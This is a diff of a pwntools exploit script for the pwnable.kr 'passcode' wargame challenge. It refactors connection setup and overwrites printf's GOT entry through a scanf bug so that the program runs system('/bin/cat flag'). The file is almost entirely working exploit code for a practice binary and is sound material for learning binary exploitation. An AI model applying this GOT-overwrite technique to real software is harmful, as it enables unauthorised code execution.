@@ -1,35 +1,39 @@
 import argparse
+import sys, os
+sys.path.append(os.environ.get('PWNFAST_PATH'))
 from pwn import *
+from pwnfast import *
 
 _p = argparse.ArgumentParser()
 _p.add_argument('-d', action="store_true")
 _p.add_argument('-r', action="store_true")
+_p.add_argument('-s', action="store_true")
 args = _p.parse_args()
 
-context.terminal = ['tmux', 'splitw', '-v', '-p', '90']
 
 PROG = './passcode'
-elf = ELF(PROG)
-
-gdb_script = ''
+host, port = 'pwnable.kr', 2222
 
 def start():
     if args.r:
-        _r = ssh('passcode', 'pwnable.kr', 2222, 'guest')
-        return _r.process('passcode')
-    elif args.d:
-        return gdb.debug(PROG, gdb_script)
+        return PwnRemote(PROG, host, port)
+    elif args.s:
+        return PwnSsh(PROG, 'passcode', host, port, 'guest')
     else:
-        return process(PROG)
+        return PwnLocal(PROG, args.d)
+
 
 ### ------------------ EXPLOIT ------------------ ###
 
+# Exploit: overwrite printf@got -> system('/bin/cat flag')
 r = start()
 
-pay = b'A' * 0x60
-pay += p32(elf.got['fflush'])
-r.sendline(pay)
-r.sendline(str(0x080485d7))
+pay = b'A' * 96
+pay += p32(r.got['printf'])
+
+r.sl(pay)
+
+system_chain = 0x0804929e
+r.sl(str(system_chain))
 
 r.interactive()
-# Sorry mom.. I got confused about scanf usage :(
